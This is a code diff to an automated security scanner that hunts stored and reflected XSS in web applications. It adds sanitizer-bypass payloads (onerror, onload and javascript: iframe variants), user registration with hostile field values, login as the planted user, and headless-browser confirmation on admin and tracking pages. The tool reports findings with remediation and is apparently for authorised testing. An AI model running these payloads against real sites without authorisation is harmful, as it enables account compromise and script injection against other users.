@@ -615,21 +615,41 @@ class ApiStoredXSS(AttackModule):
                                       response_body=resp.text),
                     tags=["xss", "stored-xss", "api-only-xss", "single-use"],
                 ))
-                return findings
+                break
         # Client-side-only validation: registration/profile fields the
-        # frontend sanitizes but the API stores raw.
+        # frontend sanitizes but the API stores raw. This MUST run even
+        # when the server-side bypass above already hit — they are
+        # distinct flaws (feedback vs user record), and returning early
+        # here previously starved this probe on every target where the
+        # feedback sanitizer was bypassable.
         hit = self._client_side_field_xss(ctx, base, headers)
         if hit is not None:
             findings.append(hit)
         return findings
 
     def _client_side_field_xss(self, ctx, base, headers):
+        """Stored XSS in a registration field the frontend sanitizes but
+        the API stores raw (client-side-only XSS protection).
+
+        Proof ladder, honest gating:
+        * browser execution on a page rendering the field -> confirmed
+        * stored raw + served-JS sink evidence for that field -> confirmed
+        * stored raw in JSON only -> suspected lead (reflection/storage in
+          a JSON context is not execution proof)
+        Negative control: the unique payload must be ABSENT from readback
+        endpoints before registration, so a later hit is our stored value,
+        not pre-existing content.
+        """
+        from .browser import (SANITIZER_BYPASS_PAYLOADS, browser_authenticate,
+                              browser_flag, bypass_payload, fetch_js_bundles,
+                              js_sink_evidence, _browser_goto)
         canary = _canary("zdcs")
-        payloads = [
-            ("username", f"<img src=x onerror={canary}>"),
-            ("name", f"<svg onload={canary}>"),
-            ("email", f"<iframe src=\"javascript:{canary}\">@{canary}.invalid"),
-            ("username", f"<<script>script>{canary}<</script>/script>"),
+        js = f"window.__zd_xss_hit='{canary}';alert(`xss`)"
+        payloads = [("username", bypass_payload(t, js))
+                    for t in SANITIZER_BYPASS_PAYLOADS[:4]]
+        payloads += [
+            ("name", bypass_payload(SANITIZER_BYPASS_PAYLOADS[1], js)),
+            ("email", f'<iframe src="javascript:alert(`xss`)">@{canary}.invalid'),
         ]
         endpoints: list[str] = []
         for sink in ctx.surface:
@@ -641,41 +661,118 @@ class ApiStoredXSS(AttackModule):
                      "/register"):
             if path not in endpoints:
                 endpoints.append(path)
+        password = "Zd-Passw0rd-123"
         for path in endpoints[:5]:
             url = base + path
-            for field, payload in payloads:
-                body = {"email": f"{canary}@example.invalid",
-                        "password": "Zd-Passw0rd-123",
-                        "passwordRepeat": "Zd-Passw0rd-123",
+            for i, (field, payload) in enumerate(payloads):
+                email = f"{canary}{i}@example.invalid"
+                # Negative control: payload absent before we store it.
+                pre = ctx.client.get(base + "/api/Users", headers=headers)
+                if pre is not None and payload in (pre.text or ""):
+                    continue
+                body = {"email": email, "password": password,
+                        "passwordRepeat": password,
                         "username": canary, "name": canary, field: payload,
                         "securityQuestion": {"id": 1},
                         "securityAnswer": canary}
+                if field == "email":
+                    body["email"] = payload
                 resp = ctx.client.post(url, json=body, headers=headers)
                 if resp is None or resp.status_code not in (200, 201):
                     continue
-                # Read back through a distinct request: collection, then
-                # identity endpoints. Raw payload there = stored, not echoed.
-                for read_url in (url, base + "/rest/user/whoami",
-                                 base + "/api/Users"):
-                    r2 = ctx.client.get(read_url, headers=headers)
+                # Log in AS the new user: identity readback then proves
+                # storage (collection endpoints usually need admin auth,
+                # and whoami under the hunt session is a different user —
+                # the two failure modes that hid this flaw before).
+                own_headers = dict(headers)
+                login_email = email if field != "email" else payload
+                lr = ctx.client.post(base + "/rest/user/login",
+                                     json={"email": login_email,
+                                           "password": password})
+                token = None
+                if lr is not None:
+                    data = _json_body(lr)
+                    if isinstance(data, dict):
+                        token = ((data.get("authentication") or {})
+                                 .get("token"))
+                if token:
+                    own_headers = {"Authorization": f"Bearer {token}",
+                                   "Cookie": f"token={token}"}
+                readback = None
+                for read_url, hdrs in (
+                        (base + "/rest/user/whoami", own_headers),
+                        (base + "/api/Users", headers),
+                        (url, headers)):
+                    r2 = ctx.client.get(read_url, headers=hdrs)
                     if r2 is not None and payload in (r2.text or ""):
-                        return Finding(confidence="confirmed",
-                            title="Client-side XSS protection bypass — registration field stores active payload via API (confirmed)",
-                            severity="high", category="xss", endpoint=url,
-                            description=(
-                                f"The `{field}` field accepted an active HTML "
-                                f"payload through the API and `{read_url}` "
-                                "serves it back raw — validation exists only "
-                                "in the client, so stored XSS reaches every "
-                                "client rendering this field."),
-                            remediation="Validate and encode user fields server-side; never rely on frontend sanitization.",
-                            evidence=Evidence(method="POST", url=url,
-                                              status=resp.status_code,
-                                              request_body=json.dumps({field: payload}),
-                                              response_headers=dict(resp.headers),
-                                              response_body=(r2.text or "")[:600]),
-                            tags=["xss", "stored-xss",
-                                  "client-side-xss-protection", "single-use"])
+                        readback = (read_url, r2)
+                        break
+                if readback is None:
+                    continue
+                read_url, r2 = readback
+                # Browser execution: render pages that list users, as the
+                # hunt session (often admin) and as the new user.
+                executed = False
+                browser = getattr(ctx, "browser", None)
+                if browser is not None:
+                    sess = getattr(ctx, "session", None)
+                    for tok in (getattr(sess, "jwt", None), token):
+                        if not tok:
+                            continue
+                        browser_authenticate(browser, base, tok)
+                        for route in ("/#/administration", "/#/admin",
+                                      "/admin", "/#/users", "/profile"):
+                            if _browser_goto(browser, base + route) \
+                                    and browser_flag(browser):
+                                executed = True
+                                break
+                        if executed:
+                            break
+                sink_ev = None
+                if not executed:
+                    sink_ev = js_sink_evidence(
+                        fetch_js_bundles(ctx.client, base), field=field)
+                if executed or sink_ev:
+                    proof = ("executed in the browser on a user-listing "
+                             "page (canary flag set)" if executed else
+                             f"rendered through `{sink_ev['sink']}` in the "
+                             f"served JS ({sink_ev['url']})")
+                    return Finding(confidence="confirmed",
+                        title="Client-side XSS protection bypass — registration field stores active payload via API (confirmed)",
+                        severity="high", category="xss", endpoint=url,
+                        description=(
+                            f"The `{field}` field accepted an active HTML "
+                            f"payload through the API, `{read_url}` serves "
+                            f"it back raw, and it is {proof} — validation "
+                            "exists only in the client, so stored XSS "
+                            "reaches every client rendering this field."),
+                        remediation="Validate and encode user fields server-side; never rely on frontend sanitization.",
+                        evidence=Evidence(method="POST", url=url,
+                                          status=resp.status_code,
+                                          request_body=json.dumps({field: payload}),
+                                          response_headers=dict(resp.headers),
+                                          response_body=(r2.text or "")[:600]),
+                        tags=["xss", "stored-xss",
+                              "client-side-xss-protection", "single-use"])
+                # Stored raw in JSON, rendering unverified: a lead, never
+                # confirmed on JSON reflection/storage alone.
+                return Finding(confidence="suspected",
+                    title="Client-side XSS protection bypass — registration field stores active payload via API (rendering unverified)",
+                    severity="medium", category="xss", endpoint=url,
+                    description=(
+                        f"The `{field}` field accepted an active HTML "
+                        f"payload through the API and `{read_url}` serves "
+                        "it back raw in JSON. No browser execution or "
+                        "field-to-sink evidence was available, so this is "
+                        "a stored-XSS lead pending render verification."),
+                    remediation="Validate and encode user fields server-side; never rely on frontend sanitization.",
+                    evidence=Evidence(method="POST", url=url,
+                                      status=resp.status_code,
+                                      request_body=json.dumps({field: payload}),
+                                      response_headers=dict(resp.headers),
+                                      response_body=(r2.text or "")[:600]),
+                    tags=["xss", "stored-xss",
+                          "client-side-xss-protection", "single-use"])
         return None
 
 
@@ -1227,15 +1324,46 @@ class ReflectedXSSHTML(AttackModule):
     owasp = ["A03"]
     default_severity = "high"
 
+    # Order-tracking client routes: the id is reflected by the SPA (and
+    # often by a track-order API) — the classic reflected-XSS sink that
+    # pure-HTTP probing only ever sees as JSON reflection.
+    _TRACK_ROUTES = ["/#/track-result?id={payload}",
+                     "/#/track-order?id={payload}",
+                     "/track-result?id={payload}",
+                     "/#/order-status?id={payload}"]
+
     def run(self, ctx: AttackContext) -> list[Finding]:
         base = _base(ctx.client)
         canary = _canary("zdr")
+        # Browser execution proof on tracking routes (sanitization-bypass
+        # payload set; alert canary also triggers app-side detection).
+        browser = getattr(ctx, "browser", None)
+        if browser is not None:
+            from .browser import browser_visit_payloads
+            hit = browser_visit_payloads(browser, base, self._TRACK_ROUTES)
+            if hit:
+                return [Finding(confidence="confirmed",
+                    title="Reflected XSS — tracking id payload executed in browser (confirmed)",
+                    severity="high", category="xss",
+                    endpoint=base + hit["route"].split("?")[0],
+                    description=(
+                        f"A sanitization-bypass payload (`{hit['payload']}`) "
+                        f"in the order-tracking id executed in the browser "
+                        f"(canary flag set) via `{hit['route']}` — reflected "
+                        "XSS in the tracking view."),
+                    remediation="HTML-encode the tracking id on render; sanitize with a strict allowlist sanitizer.",
+                    evidence=Evidence(method="GET", url=hit["url"],
+                                      status=None, response_headers={},
+                                      response_body="canary flag window.__zd_xss_hit set after tracking-id payload"),
+                    tags=["xss", "reflected-xss", "executed", "browser"])]
         payloads = [
             f"<script>{canary}</script>",
             f"<img src=x onerror={canary}>",
             f'"><svg onload={canary}>',
             f"<iframe src=\"javascript:{canary}\">",
             f"</script><script>{canary}</script>",
+            f"<<iframe>iframe src=\"javascript:{canary}\">",
+            f"<ImG src=x OnErRoR={canary}>",
         ]
         # Query-param reflection, marker-gated so non-reflecting sinks cost
         # one request, not one per payload.
@@ -1254,7 +1382,8 @@ class ReflectedXSSHTML(AttackModule):
                         return [hit]
         # Path-segment reflection (order/track/status ids reflected by APIs
         # and rendered by the SPA): marker segment first, then payloads.
-        paths: list[str] = []
+        paths: list[str] = ["/rest/track-order", "/api/track-order",
+                            "/track-order", "/rest/order/track"]
         for raw in list(ctx.endpoints or []) + [s.get("path", "") for s in ctx.surface]:
             path = "/" + str(raw).strip("/").split("?")[0]
             if re.search(r"track|order|status|search|product|user|result",
